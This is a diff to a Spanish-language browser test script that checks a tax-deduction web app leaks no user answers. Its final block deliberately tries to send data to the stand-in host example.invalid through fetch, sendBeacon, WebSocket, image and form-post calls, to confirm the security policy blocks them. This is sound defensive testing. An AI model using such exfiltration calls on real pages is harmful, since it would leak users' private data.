@@ -2,6 +2,7 @@
 //   npm run build && npm run recorrido            → todas
 //   npm run recorrido -- madrid galicia           → solo esas
 // Marca todas las situaciones, rellena todos los campos, limita la cuota, guarda, recarga y recupera. También prueba el buscador.
+// Privacidad: ninguna respuesta sale del navegador, ni a otra web ni a la nuestra, y nada se guarda sin pedirlo.
 import { spawn } from 'node:child_process';
 import { existsSync, mkdtempSync, readdirSync, readFileSync, rmSync } from 'node:fs';
 import { tmpdir } from 'node:os';
@@ -33,16 +34,23 @@ try {
   const ws = new WebSocket(pagina.webSocketDebuggerUrl);
   await new Promise((r, no) => { ws.onopen = r; ws.onerror = no; });
 
-  let n = 0, comunidad = '';
+  let n = 0, comunidad = '', atacando = false, pedidos = [];
   const pendientes = new Map();
   const mal = (texto) => { fallos.push(`${comunidad}: ${texto}`); };
   ws.onmessage = ({ data }) => {
     const m = JSON.parse(data);
     if (m.id) { pendientes.get(m.id)?.(m); pendientes.delete(m.id); return; }
     if (m.method === 'Runtime.exceptionThrown') mal(`excepción: ${m.params.exceptionDetails.exception?.description ?? m.params.exceptionDetails.text}`);
+    if (atacando) return; // los bloqueos de la última prueba son lo que se busca
     // Aquí salen también los bloqueos de la política de seguridad.
     if (m.method === 'Log.entryAdded' && m.params.entry.level === 'error') mal(`consola: ${m.params.entry.text}`);
     if (m.method === 'Network.requestWillBeSent' && !m.params.request.url.startsWith(WEB) && !m.params.request.url.startsWith('data:')) mal(`petición fuera de la web: ${m.params.request.url}`);
+    if (m.method === 'Network.requestWillBeSent' && m.params.request.url.startsWith(WEB)) {
+      const { url, method, hasPostData } = m.params.request, { pathname, search } = new URL(url);
+      pedidos.push(pathname);
+      if (method !== 'GET' || hasPostData || search) mal(`petición con datos: ${method} ${url}`);
+    }
+    if (m.method === 'Network.webSocketCreated') mal(`conexión abierta: ${m.params.url}`);
   };
   const cdp = (method, params = {}) => new Promise((r) => { pendientes.set(++n, r); ws.send(JSON.stringify({ id: n, method, params })); });
   const js = async (codigo) => {
@@ -65,6 +73,7 @@ try {
   for (comunidad of pedidas.length ? pedidas : TODAS) {
     const antes = fallos.length;
     try {
+      pedidos = [];
       await cargar();
       const r = await js(`
         pon($('#comunidad'), '${comunidad}', 'change'); $('#nacimiento').value = '1995';
@@ -98,8 +107,12 @@ try {
         $('#para-asesor').click(); await hasta('el informe', () => hoja);
         URL.createObjectURL = crear; HTMLAnchorElement.prototype.click = pulsar;
         const informe = await hoja.text();
+        const rastro = [document.cookie, location.search, location.hash, ...Object.keys(localStorage), ...Object.keys(sessionStorage)].filter(Boolean);
         $('#guardar').click();
-        return { marca: antes !== marcado && marcado, informe: { secciones: informe.split('<section').length - 1, sin: informe.split('De dónde sale:</b> <a').length - 1, raro: /undefined|NaN|[[]object/.test(informe), hecho: informe.includes('☑') }, barras: todos('.barra-anio').length, papeles: todos('#lista-papeles li').length, filas: filas.length, con: con.length, falta, raras, ancho: document.documentElement.scrollWidth, tabla: $('#ahorro-anios').innerText, avisos: $('#ahorro-avisos').innerText };`);
+        return { rastro, marca: antes !== marcado && marcado, informe: { secciones: informe.split('<section').length - 1, sin: informe.split('De dónde sale:</b> <a').length - 1, raro: /undefined|NaN|[[]object/.test(informe), hecho: informe.includes('☑') }, barras: todos('.barra-anio').length, papeles: todos('#lista-papeles li').length, filas: filas.length, con: con.length, falta, raras, ancho: document.documentElement.scrollWidth, tabla: $('#ahorro-anios').innerText, avisos: $('#ahorro-avisos').innerText };`);
+      if (r.rastro.length) mal(`queda rastro sin haber pedido guardar: ${r.rastro.join(', ')}`);
+      const sinPedir = TODAS.filter((c) => c !== 'madrid' && !pedidos.some((p) => p.startsWith(`/_astro/${c}.`)));
+      if (sinPedir.length) mal(`lo que se descarga delata la comunidad elegida: no se pide ${sinPedir.join(', ')}`);
       if (!r.con) mal('no se calcula ninguna deducción');
       if (r.falta.length) mal(`rellenadas y aún piden datos: ${r.falta.join(', ')}`);
       if (r.raras.length) mal(`texto raro en: ${r.raras.join(', ')}`);
@@ -125,6 +138,23 @@ try {
     } catch (e) { mal(e.message); console.log(`MAL  ${comunidad}`); }
     await js('localStorage.clear()');
   }
+  // Se intenta sacar un dato por todas las vías: la política de seguridad tiene que pararlas.
+  comunidad = 'privacidad';
+  await cargar();
+  atacando = true;
+  const paradas = await js(`
+    const vistas = new Set(); addEventListener('securitypolicyviolation', (e) => vistas.add(e.effectiveDirective + ' ' + e.blockedURI));
+    const fuera = 'https://example.invalid/?dato=1', dentro = location.origin + '/robo?dato=1';
+    let respondidas = 0;
+    for (const u of [fuera, dentro]) { await fetch(u, { mode: 'no-cors' }).then(() => respondidas++, () => {}); navigator.sendBeacon(u, 'dato'); }
+    try { new WebSocket('wss://example.invalid/'); } catch { /* también vale */ }
+    new Image().src = fuera;
+    const f = document.createElement('form'); f.action = fuera; f.method = 'post'; document.body.append(f); HTMLFormElement.prototype.submit.call(f);
+    await new Promise((r) => setTimeout(r, 500));
+    const directivas = [...vistas].map((v) => v.split(' ')[0]);
+    return { respondidas, conexiones: directivas.filter((d) => d === 'connect-src').length, faltan: ['connect-src', 'img-src', 'form-action'].filter((d) => !directivas.includes(d)) };`);
+  if (paradas.respondidas || paradas.faltan.length || paradas.conexiones < 3) mal(`la política de seguridad deja pasar algo: ${JSON.stringify(paradas)}`);
+  else console.log('bien privacidad: no sale nada');
   await Promise.race([cdp('Browser.close'), espera(2000)]);
 } catch (e) { fallos.push(e.message); } finally {
   web.kill(); chrome.kill();
